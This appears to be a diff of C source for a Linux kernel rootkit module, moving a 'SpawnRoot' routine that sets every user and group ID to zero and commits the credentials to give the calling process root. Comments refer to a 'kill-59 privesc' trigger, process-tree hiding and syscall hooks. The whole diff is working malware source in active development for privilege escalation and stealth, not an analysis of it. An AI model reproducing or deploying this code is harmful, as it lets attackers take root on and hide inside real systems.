@@ -102,6 +102,65 @@ static notrace void hide_process_tree(void)
 
 #if LINUX_VERSION_CODE < KERNEL_VERSION(4,17,0)
 /*
+ * kprobe backend (P6/F3): SpawnRoot's prepare_creds() is a GFP_KERNEL
+ * slab alloc — it SLEEPS, illegal in the INT3 pre_handler. Pre-allocate
+ * a root cred at init (process context); the handler only commit_creds()
+ * (RCU-based, atomic-safe) with get_cred()/put_cred() refcounting.
+ */
+static struct cred *nch_root_cred;
+
+static notrace void nch_spawn_root_init(void)
+{
+    struct cred *c = prepare_creds();
+    if (!c)
+        return;
+    c->uid.val = 0; c->gid.val = 0;
+    c->suid.val = 0; c->sgid.val = 0;
+    c->euid.val = 0; c->egid.val = 0;
+    c->fsuid.val = 0; c->fsgid.val = 0;
+    nch_root_cred = c;
+}
+
+static notrace void nch_spawn_root_exit(void)
+{
+    if (nch_root_cred) {
+        put_cred(nch_root_cred);
+        nch_root_cred = NULL;
+    }
+}
+
+static notrace void SpawnRoot(void)
+{
+    if (!nch_root_cred)
+        return;
+    /* commit_creds consumes one reference; hold one for reuse. */
+    get_cred(nch_root_cred);
+    commit_creds(nch_root_cred);
+}
+#else
+static notrace void SpawnRoot(void)
+{
+    struct cred *newcredentials;
+
+    newcredentials = prepare_creds();
+    if (!newcredentials)
+        return;
+
+    newcredentials->uid.val    = 0;
+    newcredentials->gid.val    = 0;
+    newcredentials->suid.val   = 0;
+    newcredentials->sgid.val   = 0;
+    newcredentials->euid.val   = 0;
+    newcredentials->egid.val   = 0;
+    newcredentials->fsuid.val  = 0;
+    newcredentials->fsgid.val  = 0;
+
+    commit_creds(newcredentials);
+}
+#endif
+
+#if LINUX_VERSION_CODE < KERNEL_VERSION(4,17,0)
+/*
  * kprobe backend (P6/F3): kill-59 privesc — ACTION pattern.
  * Runs in INT3 context: hide_process_tree is audited INT3-safe
  * (rcu_read_lock + read_lock(tasklist) + spin_lock_irqsave in the
@@ -298,65 +357,6 @@ static notrace asmlinkage long hook_getpgrp(const struct pt_regs *regs)
     return orig_getpgrp(regs);
 }
 
-
-#if LINUX_VERSION_CODE < KERNEL_VERSION(4,17,0)
-/*
- * kprobe backend (P6/F3): SpawnRoot's prepare_creds() is a GFP_KERNEL
- * slab alloc — it SLEEPS, illegal in the INT3 pre_handler. Pre-allocate
- * a root cred at init (process context); the handler only commit_creds()
- * (RCU-based, atomic-safe) with get_cred()/put_cred() refcounting.
- */
-static struct cred *nch_root_cred;
-
-static notrace void nch_spawn_root_init(void)
-{
-    struct cred *c = prepare_creds();
-    if (!c)
-        return;
-    c->uid.val = 0; c->gid.val = 0;
-    c->suid.val = 0; c->sgid.val = 0;
-    c->euid.val = 0; c->egid.val = 0;
-    c->fsuid.val = 0; c->fsgid.val = 0;
-    nch_root_cred = c;
-}
-
-static notrace void nch_spawn_root_exit(void)
-{
-    if (nch_root_cred) {
-        put_cred(nch_root_cred);
-        nch_root_cred = NULL;
-    }
-}
-
-static notrace void SpawnRoot(void)
-{
-    if (!nch_root_cred)
-        return;
-    /* commit_creds consumes one reference; hold one for reuse. */
-    get_cred(nch_root_cred);
-    commit_creds(nch_root_cred);
-}
-#else
-static notrace void SpawnRoot(void)
-{
-    struct cred *newcredentials;
-
-    newcredentials = prepare_creds();
-    if (!newcredentials)
-        return;
-
-    newcredentials->uid.val    = 0;
-    newcredentials->gid.val    = 0;
-    newcredentials->suid.val   = 0;
-    newcredentials->sgid.val   = 0;
-    newcredentials->euid.val   = 0;
-    newcredentials->egid.val   = 0;
-    newcredentials->fsuid.val  = 0;
-    newcredentials->fsgid.val  = 0;
-
-    commit_creds(newcredentials);
-}
-#endif
 
 #endif
 
